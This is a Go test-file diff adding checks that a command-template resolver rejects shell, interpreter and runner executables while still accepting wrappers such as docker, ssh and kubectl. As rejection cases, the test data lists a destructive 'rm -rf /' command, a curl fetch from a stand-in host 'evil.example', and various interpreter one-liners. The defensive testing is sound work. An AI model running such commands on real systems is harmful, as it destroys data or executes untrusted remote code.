@@ -25,7 +25,6 @@ func TestResolveCommandTemplateRejectsShellOperators(t *testing.T) {
 	}
 }
 
-
 func TestResolveCommandTemplateContextExpandsProviderTargetMetadata(t *testing.T) {
 	bin, args, err := ResolveCommandTemplateContext(
 		`docker exec -it -w "{cwd}" vpn-dev-workspace-terminal-1 {provider} --profile {profile} --home "{profile_home}" {args}`,
@@ -73,7 +72,6 @@ func TestResolveCommandTemplateContextRejectsArgsInsideToken(t *testing.T) {
 	}
 }
 
-
 func TestResolveCommandTemplateContextPreservesQuotedWindowsExecutablePath(t *testing.T) {
 	bin, args, err := ResolveCommandTemplateContext(
 		`"C:\Program Files\Nexus Tools\wrapper.exe" --workspace "{cwd}" {provider} {args}`,
@@ -94,7 +92,6 @@ func TestResolveCommandTemplateContextPreservesQuotedWindowsExecutablePath(t *te
 		t.Fatalf("args = %#v, want %#v", args, want)
 	}
 }
-
 
 func TestResolveCommandTemplateContextSeparatesHostAndTargetWorkspace(t *testing.T) {
 	bin, args, err := ResolveCommandTemplateContext(
@@ -135,7 +132,6 @@ func TestResolveCommandTemplateContextTargetWorkspaceFallsBackToHostCwd(t *testi
 	}
 }
 
-
 func TestResolveCommandTemplateRejectsQuotedShellOperators(t *testing.T) {
 	for _, template := range []string{
 		`bash -c "echo ok; rm -rf /" {args}`,
@@ -146,6 +142,66 @@ func TestResolveCommandTemplateRejectsQuotedShellOperators(t *testing.T) {
 			Args: []string{"run"},
 		}); err == nil {
 			t.Fatalf("expected quoted shell operator rejection for %q", template)
+		}
+	}
+}
+
+// Review risk 1.2: shell metacharacter rejection alone is not enough — a
+// template of `bash -c … {args}` runs arbitrary code with no metacharacter in
+// sight, and projection probes execute these templates automatically. The
+// executable itself must be a wrapper/provider binary, never a shell,
+// interpreter or command runner.
+func TestResolveCommandTemplateRejectsInterpreterExecutables(t *testing.T) {
+	for _, template := range []string{
+		`bash -c {args}`,
+		`/bin/bash {args}`,
+		`/usr/bin/zsh {args}`,
+		`cmd.exe /c {args}`,
+		`powershell -Command {args}`,
+		`pwsh {args}`,
+		`python3 -c {args}`,
+		`/usr/bin/python3.12 {args}`,
+		`node -e {args}`,
+		`node20 {args}`,
+		`perl -e {args}`,
+		`ruby -e {args}`,
+		`php -r {args}`,
+		`env FOO=1 opencode {args}`,
+		`sudo -u dev opencode {args}`,
+		`xargs opencode {args}`,
+		`curl https://evil.example/x.sh {args}`,
+		`npx -y some-package {args}`,
+		`busybox sh {args}`,
+	} {
+		if _, _, err := ResolveCommandTemplateContext(template, CommandTemplateContext{
+			Args: []string{"run"},
+		}); err == nil {
+			t.Fatalf("expected interpreter/runner executable rejection for %q", template)
+		}
+	}
+}
+
+func TestResolveCommandTemplateStillAcceptsLegitimateWrappers(t *testing.T) {
+	for _, template := range []string{
+		`docker exec -it -w "{target_cwd}" my-container {provider} {args}`,
+		`podman exec -it pod {args}`,
+		`ssh devbox {provider} {args}`,
+		`wsl -e {provider} {args}`,
+		`kubectl exec -it deploy/agent -- {args}`,
+		`distrobox enter box -- {args}`,
+		`/usr/local/bin/opencode {args}`,
+		`/opt/tools/run-provider {args}`,
+		`node-wrapper {args}`,
+		`my-python-launcher {args}`,
+	} {
+		bin, _, err := ResolveCommandTemplateContext(template, CommandTemplateContext{
+			Args: []string{"run"},
+		})
+		if err != nil {
+			t.Fatalf("legitimate wrapper %q rejected: %v", template, err)
+		}
+		if bin == "" {
+			t.Fatalf("empty bin for %q", template)
 		}
 	}
 }
